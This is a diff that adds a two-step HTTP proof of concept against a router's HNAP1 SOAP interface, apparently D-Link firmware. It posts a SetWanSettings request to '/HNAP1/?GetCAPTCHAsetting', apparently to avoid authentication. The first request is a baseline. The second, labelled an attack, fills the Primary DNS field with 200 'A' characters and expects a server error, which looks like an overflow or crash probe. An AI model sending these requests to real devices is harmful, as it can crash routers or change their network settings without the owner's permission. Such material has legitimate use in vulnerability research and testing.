@@ -1,0 +1,16 @@
+[Step 1] 基线（Primary=1.1.1.1, 预期200 OK）
+POST /HNAP1/?GetCAPTCHAsetting HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://purenetworks.com/HNAP1/SetWanSettings"
+Content-Length: 470
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><SetWanSettings xmlns="http://purenetworks.com/HNAP1/"><Type>Static</Type><ConfigDNS><Primary>1.1.1.1</Primary><Secondary>2.2.2.2</Secondary></ConfigDNS><MTU>1500</MTU><IPAddress>10.0.0.2</IPAddress><SubnetMask>255.255.255.0</SubnetMask><Gateway>10.0.0.1</Gateway><MacAddress>zz:zz:zz:zz:zz:zz</MacAddress></SetWanSettings></soap:Body></soap:Envelope>
+[Step 2] 攻击（Primary=200×A, 预期500）
+POST /HNAP1/?GetCAPTCHAsetting HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://purenetworks.com/HNAP1/SetWanSettings"
+Content-Length: 663
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><SetWanSettings xmlns="http://purenetworks.com/HNAP1/"><Type>Static</Type><ConfigDNS><Primary>AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA</Primary><Secondary>2.2.2.2</Secondary></ConfigDNS><MTU>1500</MTU><IPAddress>10.0.0.2</IPAddress><SubnetMask>255.255.255.0</SubnetMask><Gateway>10.0.0.1</Gateway><MacAddress>zz:zz:zz:zz:zz:zz</MacAddress></SetWanSettings></soap:Body></soap:Envelope>
